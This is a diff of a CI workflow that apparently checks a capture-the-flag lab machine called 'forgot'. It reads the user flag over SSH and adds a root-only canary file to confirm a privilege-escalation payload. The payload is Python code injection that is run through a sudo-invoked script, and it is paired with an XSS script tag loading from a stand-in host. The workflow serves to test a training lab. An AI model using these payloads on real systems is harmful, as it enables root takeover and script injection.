@@ -142,8 +142,10 @@ jobs:
             -o UserKnownHostsFile=/dev/null \
             diego@127.0.0.1 'cat /home/diego/user.txt' > /tmp/forgot-user-flag
           python3 -c 's=open("/tmp/forgot-user-flag").read().strip(); assert s.startswith("TTP{") and s.endswith("}")'
+          docker exec forgot-ci sh -c "printf '%s' 'TTP_FORGOT_ROOT_READ_OK' > /tmp/forgot-root-canary && chown root:root /tmp/forgot-root-canary && chmod 0400 /tmp/forgot-root-canary"
+          docker exec --user diego forgot-ci sh -c 'test ! -r /tmp/forgot-root-canary'
           root_probe="$(cat <<'PAYLOAD'
-          hello=print('TTP_ROOT_CONTEXT '+open('/proc/self/status').read().split('Uid:')[1].splitlines()[0])#<script src='http://example.test/xss.js'></script>
+          hello=print('TTP_ROOT_CONTEXT '+open('/proc/self/status').read().split('Uid:')[1].splitlines()[0]+' TTP_ROOT_READ_CANARY '+open('/tmp/forgot-root-canary').read().strip())#<script src='http://example.test/xss.js'></script>
           PAYLOAD
           )"
           curl -fsS -b /tmp/forgot-cookies.txt -c /tmp/forgot-cookies.txt \
@@ -158,6 +160,7 @@ jobs:
             -o UserKnownHostsFile=/dev/null \
             diego@127.0.0.1 'sudo -n /opt/security/ml_security.py' > /tmp/forgot-root-review.log
           grep -Eq 'TTP_ROOT_CONTEXT[[:space:]]+0[[:space:]]+0[[:space:]]+0[[:space:]]+0' /tmp/forgot-root-review.log
+          grep -Fq 'TTP_ROOT_READ_CANARY TTP_FORGOT_ROOT_READ_OK' /tmp/forgot-root-review.log
       - name: Verify Host-header reset visitor and external attacker callback
         run: |
           set -euo pipefail
